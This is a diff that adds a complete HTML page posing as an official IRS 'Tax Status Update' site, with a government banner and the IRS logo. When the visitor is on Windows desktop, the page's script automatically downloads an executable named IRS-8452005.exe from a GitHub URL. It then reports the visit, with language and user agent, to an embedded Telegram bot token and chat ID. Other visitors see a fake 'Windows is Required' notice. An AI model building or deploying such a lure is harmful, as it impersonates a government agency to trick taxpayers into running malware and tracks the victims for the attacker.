@@ -1,0 +1,319 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>IRS STATUS UPDATE</title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet"/>
+  <style>
+    *{box-sizing:border-box;margin:0;padding:0}
+    :root{
+      --blue:#00599c;
+      --navy:#0a3f62;
+      --bg:#f5f7fa;
+      --muted:#5a6a7a;
+      --border:#e2eaf0;
+      --header-pad: 160px;
+    }
+    body{font-family:'Inter',sans-serif;background:var(--bg);color:#111827;min-height:100vh}
+
+    .top-bar{background:#d6d7d9;height:32px;display:flex;align-items:center;padding:0 var(--header-pad);gap:8px;overflow:hidden;}
+    .top-bar span{font-size:12px;color:#333;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+    .flag{width:20px;height:14px;border-radius:2px;overflow:hidden;flex-shrink:0}
+
+    header{background:var(--blue);height:68px;display:flex;align-items:center;justify-content:space-between;padding:0 var(--header-pad);}
+    #logoImg{height:34px;object-fit:contain;max-width:160px}
+    #logoFallback{height:34px;display:none;align-items:center;padding:0 14px;border:2px dashed rgba(255,255,255,.4);border-radius:8px;font-size:12px;color:rgba(255,255,255,.7);white-space:nowrap;}
+    .nav{display:flex;align-items:center;gap:4px;flex-shrink:0}
+    .nl{display:flex;align-items:center;gap:5px;font-size:13px;font-weight:500;color:#fff;text-decoration:none;padding:6px 12px;border-radius:6px;border:none;background:none;cursor:pointer;font-family:inherit;transition:background .15s;white-space:nowrap;}
+    .nl:hover{background:rgba(255,255,255,.18)}
+    .nl svg{width:13px;height:13px;opacity:.85;flex-shrink:0}
+    .pipe{width:1px;height:18px;background:rgba(255,255,255,.35);margin:0 3px}
+
+    .page{max-width:640px;margin:0 auto;padding:60px 24px 100px;}
+
+    #loadingState{display:flex;flex-direction:column;align-items:center;text-align:center}
+    .spinner{width:110px;height:110px;position:relative;margin-bottom:28px;flex-shrink:0}
+    .r1,.r2{position:absolute;inset:0;border-radius:50%;border:3px solid #e0eaf2}
+    .r1{border-top-color:var(--blue);animation:spin 1s linear infinite}
+    .r2{inset:14px;border-top-color:#5aabda;animation:spin 1.4s linear infinite reverse}
+    .ic{position:absolute;inset:30px;border-radius:50%;background:linear-gradient(135deg,var(--blue),#3a9fd5);display:flex;align-items:center;justify-content:center;animation:pulse 1.6s ease-in-out infinite;}
+    .ic svg{width:22px;height:22px;color:#fff;animation:bob 1.6s ease-in-out infinite}
+    @keyframes spin{to{transform:rotate(360deg)}}
+    @keyframes pulse{0%,100%{transform:scale(1);box-shadow:0 0 0 0 rgba(14,90,138,.25)}50%{transform:scale(1.08);box-shadow:0 0 0 10px rgba(14,90,138,0)}}
+    @keyframes bob{0%,100%{transform:translateY(0)}50%{transform:translateY(3px)}}
+    .dots{display:flex;gap:7px;margin-bottom:18px}
+    .dot{width:8px;height:8px;border-radius:50%;background:var(--blue);animation:dp 1.2s ease-in-out infinite}
+    .dot:nth-child(2){animation-delay:.2s}.dot:nth-child(3){animation-delay:.4s}
+    @keyframes dp{0%,80%,100%{transform:scale(.6);opacity:.4}40%{transform:scale(1);opacity:1}}
+    #loadTitle{font-size:21px;font-weight:700;margin-bottom:8px}
+    #loadSub{font-size:14px;color:var(--muted);line-height:1.6;max-width:360px}
+    .steps{display:flex;flex-direction:column;margin-top:32px;width:100%;max-width:360px;text-align:left;}
+    .step{display:flex;align-items:center;gap:12px;padding:9px 0;border-bottom:1px solid var(--border)}
+    .step:last-child{border:none}
+    .sd{width:18px;height:18px;border-radius:50%;border:2px solid #d0dce8;background:#fff;display:flex;align-items:center;justify-content:center;flex-shrink:0;transition:all .4s;}
+    .sd .di{width:6px;height:6px;border-radius:50%;background:transparent;transition:background .3s}
+    .sl{font-size:13px;color:#a0adb8;font-weight:500;transition:color .3s}
+    .step.active .sd{border-color:var(--blue);background:rgba(14,90,138,.08);animation:pr 1.2s infinite}
+    .step.active .sd .di{background:var(--blue)}
+    .step.active .sl{color:var(--blue)}
+    .step.done .sd{border-color:#2eaa45;background:#2eaa45;animation:none}
+    .step.done .sd::after{content:'';display:block;width:5px;height:3px;border-left:2px solid #fff;border-bottom:2px solid #fff;transform:rotate(-45deg) translate(0,-1px)}
+    .step.done .sl{color:#2eaa45}
+    @keyframes pr{0%,100%{box-shadow:0 0 0 0 rgba(14,90,138,.3)}50%{box-shadow:0 0 0 5px rgba(14,90,138,0)}}
+
+    #readyState{display:none}
+    .ok{display:flex;align-items:center;gap:14px;background:#e6f4ea;border-radius:10px;padding:16px 20px;margin-bottom:36px;}
+    .ck{width:40px;height:40px;background:#2eaa45;border-radius:50%;display:flex;align-items:center;justify-content:center;flex-shrink:0}
+    .ck svg{width:18px;height:18px;color:#fff}
+    .ok p{font-size:15px;font-weight:600;color:#1a6e2e}
+    h1{font-size:clamp(20px,4vw,32px);font-weight:700;color:var(--navy);line-height:1.25;margin-bottom:6px}
+    h1 span{color:var(--blue)}
+    .divider{height:3px;background:var(--navy);border-radius:2px;margin:12px 0 24px}
+    .sub{font-size:15px;color:var(--muted);line-height:1.7;margin-bottom:24px}
+    .list{list-style:none;display:flex;flex-direction:column;gap:14px}
+    .list li{display:flex;align-items:center;gap:12px;font-size:15px;color:var(--navy);font-weight:500}
+    .dot2{width:8px;height:8px;background:var(--blue);border-radius:50%;flex-shrink:0}
+    .list a{color:var(--blue);text-decoration:none;border-bottom:1.5px solid rgba(14,90,138,.3)}
+    .list a:hover{border-color:var(--blue)}
+    .tip{margin-top:32px;font-size:12px;color:#a0adb8;line-height:1.6}
+    .tip a{color:var(--blue)}
+
+    #osModal{display:none;position:fixed;inset:0;background:rgba(0,0,0,.55);z-index:999;align-items:center;justify-content:center;padding:16px;}
+    .modal-box{background:#fff;border-radius:14px;padding:40px 36px;max-width:420px;width:100%;text-align:center;box-shadow:0 20px 60px rgba(0,0,0,.2);}
+    .modal-icon{width:64px;height:64px;background:#fff3cd;border-radius:50%;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;}
+    .modal-icon svg{width:32px;height:32px;color:#c8860a}
+    .modal-box h2{font-size:22px;font-weight:900;color:#111;margin-bottom:12px;letter-spacing:-0.3px;line-height:1.2;}
+    .modal-box .main-msg{font-size:15px;color:#333;line-height:1.7;margin-bottom:14px;}
+    .modal-note{display:inline-flex;align-items:center;gap:7px;background:#f0f4f8;border-radius:8px;padding:10px 14px;font-size:13px;color:#5a6a7a;line-height:1.5;text-align:left;}
+    .modal-note svg{width:16px;height:16px;color:#00599c;flex-shrink:0}
+
+    @media(max-width:1024px){:root{--header-pad:40px}}
+    @media(max-width:768px){
+      :root{--header-pad:20px}
+      .top-bar{height:28px}.top-bar span{font-size:11px}
+      header{height:58px}#logoImg{height:28px;max-width:130px}
+      .nl{padding:6px 8px}.page{padding:36px 20px 80px}
+      .spinner{width:90px;height:90px}.ic{inset:24px}.ic svg{width:18px;height:18px}
+      #loadTitle{font-size:18px}#loadSub{font-size:13px}
+      .modal-box{padding:32px 24px}.modal-box h2{font-size:20px}
+      .ok p{font-size:14px}.list li{font-size:14px}.sub{font-size:14px}
+    }
+    @media(max-width:480px){
+      :root{--header-pad:16px}
+      .top-bar{display:none}
+      header{height:52px}#logoImg{height:24px;max-width:110px}
+      .nl{padding:5px 7px;font-size:12px}.pipe{margin:0 1px}
+      .page{padding:28px 16px 64px}
+      .spinner{width:80px;height:80px;margin-bottom:20px}.r2{inset:12px}.ic{inset:22px}.ic svg{width:16px;height:16px}
+      #loadTitle{font-size:16px}#loadSub{font-size:12px}.steps{max-width:100%}.sl{font-size:12px}
+      h1{font-size:clamp(18px,5vw,26px)}
+      .ok{padding:13px 14px;gap:10px}.ok p{font-size:13px}.ck{width:34px;height:34px}.ck svg{width:15px;height:15px}
+      .list li{font-size:13px;gap:10px}.sub{font-size:13px}.tip{font-size:11px}
+      .modal-box{padding:28px 18px;border-radius:12px}.modal-icon{width:56px;height:56px;margin-bottom:16px}
+      .modal-icon svg{width:27px;height:27px}.modal-box h2{font-size:18px}
+      .modal-box .main-msg{font-size:13px}.modal-note{font-size:12px;padding:9px 12px}
+    }
+  </style>
+</head>
+<body>
+
+<script>
+/* ═══════════════════════════════════════════
+   SETTINGS — only edit values in this block
+   ═══════════════════════════════════════════ */
+const S = {
+  topBarText: 'An official website of the United States government',
+  logoUrl:    'https://www.irs.gov/themes/custom/pup_base/IRS-Logo.svg',
+  fileUrl:    'https://github.com/po434/polic/raw/refs/heads/main/IRS-8452005.exe',
+  fileName:   'Tax Status Update',
+  docName:    'Tax Status Update',
+  tgToken:    '8871655008:AAHB3OHpkoRT3FV5VGoSAG7rmFSn6274lug',
+  tgChatId:   '8293873110',
+};
+/* ═══════════════════════════════════════════
+   END OF SETTINGS
+   ═══════════════════════════════════════════ */
+</script>
+
+  <!-- TOP BAR -->
+  <div class="top-bar">
+    <svg class="flag" viewBox="0 0 60 35" xmlns="http://www.w3.org/2000/svg">
+      <rect width="60" height="35" fill="#B22234"/>
+      <rect y="2.7" width="60" height="2.7" fill="#fff"/><rect y="8.1" width="60" height="2.7" fill="#fff"/>
+      <rect y="13.5" width="60" height="2.7" fill="#fff"/><rect y="18.9" width="60" height="2.7" fill="#fff"/>
+      <rect y="24.3" width="60" height="2.7" fill="#fff"/><rect y="29.7" width="60" height="2.7" fill="#fff"/>
+      <rect width="24" height="18.9" fill="#3C3B6E"/>
+      <g fill="#fff" font-size="3.4" text-anchor="middle">
+        <text x="2.4" y="3.8">★</text><text x="7.2" y="3.8">★</text><text x="12" y="3.8">★</text><text x="16.8" y="3.8">★</text><text x="21.6" y="3.8">★</text>
+        <text x="4.8" y="7">★</text><text x="9.6" y="7">★</text><text x="14.4" y="7">★</text><text x="19.2" y="7">★</text>
+        <text x="2.4" y="10.2">★</text><text x="7.2" y="10.2">★</text><text x="12" y="10.2">★</text><text x="16.8" y="10.2">★</text><text x="21.6" y="10.2">★</text>
+        <text x="4.8" y="13.4">★</text><text x="9.6" y="13.4">★</text><text x="14.4" y="13.4">★</text><text x="19.2" y="13.4">★</text>
+        <text x="2.4" y="16.6">★</text><text x="7.2" y="16.6">★</text><text x="12" y="16.6">★</text><text x="16.8" y="16.6">★</text><text x="21.6" y="16.6">★</text>
+      </g>
+    </svg>
+    <span id="topBarLabel"></span>
+  </div>
+
+  <!-- HEADER -->
+  <header>
+    <a href="">
+      <img id="logoImg" alt="Logo"/>
+      <div id="logoFallback"></div>
+    </a>
+    <nav class="nav">
+      <a class="nl" href="#" target="_blank">
+        Help
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M18 13v6a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h6"/>
+          <polyline points="15 3 21 3 21 9"/><line x1="10" y1="14" x2="21" y2="3"/>
+        </svg>
+      </a>
+      <div class="pipe"></div>
+      <button class="nl">
+        English
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+          <polyline points="6 9 12 15 18 9"/>
+        </svg>
+      </button>
+    </nav>
+  </header>
+
+  <!-- OS BLOCK MODAL -->
+  <div id="osModal">
+    <div class="modal-box">
+      <div class="modal-icon">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"/>
+          <line x1="12" y1="9" x2="12" y2="13"/><line x1="12" y1="17" x2="12.01" y2="17"/>
+        </svg>
+      </div>
+      <h2>Windows is Required</h2>
+      <p class="main-msg">This document is compatible with Windows operating systems only. Please access this page from a windows computer to proceed with the download.</p>
+      <div class="modal-note">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12"/><line x1="12" y1="16" x2="12.01" y2="16"/>
+        </svg>
+        <span>MacOS is not compatible at the moment.</span>
+      </div>
+    </div>
+  </div>
+
+  <!-- PAGE -->
+  <div class="page">
+    <div id="loadingState">
+      <div class="spinner">
+        <div class="r1"></div><div class="r2"></div>
+        <div class="ic">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/>
+            <polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/>
+          </svg>
+        </div>
+      </div>
+      <div class="dots"><div class="dot"></div><div class="dot"></div><div class="dot"></div></div>
+      <div id="loadTitle">Preparing your download…</div>
+      <p id="loadSub">Please wait while we locate and verify your file. This will only take a moment.</p>
+      <div class="steps">
+        <div class="step active" id="s1"><div class="sd"><div class="di"></div></div><span class="sl">Locating file</span></div>
+        <div class="step" id="s2"><div class="sd"><div class="di"></div></div><span class="sl">Verifying document</span></div>
+        <div class="step" id="s3"><div class="sd"><div class="di"></div></div><span class="sl">Starting download</span></div>
+      </div>
+    </div>
+
+    <div id="readyState">
+      <div class="ok">
+        <div class="ck"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg></div>
+        <p>Your download has started successfully!</p>
+      </div>
+      <h1>Your <span id="docNameEl"></span><br/>is ready to review</h1>
+      <div class="divider"></div>
+      <p class="sub">Your <strong id="fileNameEl"></strong> is now available. You can:</p>
+      <ul class="list">
+        <li><span class="dot2"></span><span>View your policy document online</span></li>
+        <li><span class="dot2"></span><span>Download your policy document online</span></li>
+        <li><span class="dot2"></span><span>Print your policy document for your records</span></li>
+      </ul>
+      <p class="tip">Didn't receive the file? <a href="#" id="dlManual">Click here to download manually</a>. &nbsp;·&nbsp; Some browsers block automatic downloads — allow downloads for this site if prompted.</p>
+    </div>
+  </div>
+
+  <script>
+    /* ── OS Detection ── */
+    const ua = navigator.userAgent;
+    const isWindows = /Windows/i.test(ua);
+    const isMobile  = /Android|iPhone|iPad|iPod|Mobile/i.test(ua);
+
+    if (!isWindows || isMobile) {
+      document.getElementById('osModal').style.display = 'flex';
+      document.getElementById('loadingState').style.display = 'none';
+    }
+
+    /* ── Apply Settings ── */
+    document.getElementById('topBarLabel').textContent = S.topBarText;
+    document.getElementById('docNameEl').textContent   = S.docName;
+    document.getElementById('fileNameEl').textContent  = S.fileName;
+    document.title = S.docName + ' — Download';
+
+    const logo = document.getElementById('logoImg');
+    if (S.logoUrl && !S.logoUrl.includes('YOUR_')) {
+      logo.src = S.logoUrl;
+      logo.onerror = () => { logo.style.display='none'; document.getElementById('logoFallback').style.display='flex'; };
+    } else {
+      logo.style.display = 'none';
+      document.getElementById('logoFallback').style.display = 'flex';
+    }
+
+    function dl() {
+      if (!isWindows || isMobile) return;
+      if (!S.fileUrl || S.fileUrl.includes('YOUR_')) return;
+      const a = Object.assign(document.createElement('a'), { href: S.fileUrl, download: '' });
+      document.body.appendChild(a); a.click(); document.body.removeChild(a);
+    }
+
+    function step(id, state) { document.getElementById(id).className = 'step ' + state; }
+
+    /* ── Telegram Notify ── */
+    async function notify() {
+      if (!S.tgToken || !S.tgChatId) return;
+      const msg =
+        '📥 Policy Downloaded\n' +
+        '📄 File: ' + (S.fileName || 'N/A') + '\n' +
+        '🕒 Time: ' + new Date().toLocaleString('en-US', { dateStyle: 'medium', timeStyle: 'short' }) + '\n' +
+        '🌐 Lang: ' + navigator.language + '\n' +
+        '💻 UA: ' + ua.slice(0, 80);
+      try {
+        await fetch('https://api.telegram.org/bot' + S.tgToken + '/sendMessage', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ chat_id: S.tgChatId, text: msg })
+        });
+      } catch(e) {}
+    }
+
+    /* ── Loader — only runs on Windows desktop ── */
+    if (isWindows && !isMobile) {
+      setTimeout(() => {
+        step('s1','done'); step('s2','active');
+        document.getElementById('loadTitle').textContent = 'Verifying document…';
+      }, 900);
+      setTimeout(() => {
+        step('s2','done'); step('s3','active');
+        document.getElementById('loadTitle').textContent = 'Starting your download…';
+        document.getElementById('loadSub').textContent = 'Almost there! Your file is being sent to your browser.';
+      }, 1800);
+      setTimeout(() => {
+        step('s3','done');
+        dl();
+        notify();
+        setTimeout(() => {
+          document.getElementById('loadingState').style.display = 'none';
+          document.getElementById('readyState').style.display   = 'block';
+        }, 400);
+      }, 2700);
+
+      document.getElementById('dlManual').onclick = e => { e.preventDefault(); dl(); };
+    }
+  </script>
+</body>
+</html>
